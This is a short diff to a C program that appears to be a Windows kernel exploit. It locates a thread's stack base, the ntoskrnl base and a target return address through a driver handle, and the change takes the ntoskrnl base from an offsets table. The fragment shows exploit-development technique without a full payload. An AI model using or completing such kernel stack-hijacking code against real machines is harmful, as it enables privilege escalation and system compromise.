@@ -65,7 +65,7 @@ int main(int argc, char** argv) {
         UINT64 stackbase = stackbasefinder(driver, tidaddr, offsets);
         printf("stack base of thread: %llx\n", stackbase);
 
-        UINT64 ntobase = getntoskrnlbase(driver, offsets);
+        UINT64 ntobase = offsets.NTOSKRNLbase;
         printf("nroskrnlbase: %llx\n", ntobase);
 
         UINT64 targetret = targetretaddress(driver, stackbase, ntobase, offsets);
